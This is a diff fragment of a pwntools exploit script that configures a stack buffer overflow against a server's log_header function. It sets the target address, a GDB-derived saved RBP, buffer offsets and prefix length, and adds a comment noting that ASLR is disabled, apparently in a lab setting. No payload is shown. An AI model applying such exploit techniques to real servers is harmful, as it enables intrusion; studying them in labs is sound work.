@@ -36,8 +36,11 @@ from pwn import *
 ### CONFIGS ###
 server_addr = "10.0.2.15"
 port = 8080 
+
 #original_rbp = 0x7ffff7608a00 # The rbp value for a normal execution of log_header when N = 1 (get this with GDB)
 original_rbp = 0x7ffff760aa00 # The rbp value for a normal execution of log_header when N = 1 (get this with GDB)
+#The script assumes that the address remains predictable because ASLR is disabled in this scenario.
+
 input_buffer_rbp_offset = 0x250 # The input buffer starts at original_rbp-0x250 (see disassembly)
 # On a conventional x86-64 stack frame, the saved return address is another 8 bytes above the saved RBP
 input_buffer_prefix_len = 49 # The server already adds 49 bytes at the start of the input buffer ("== Request from"...)
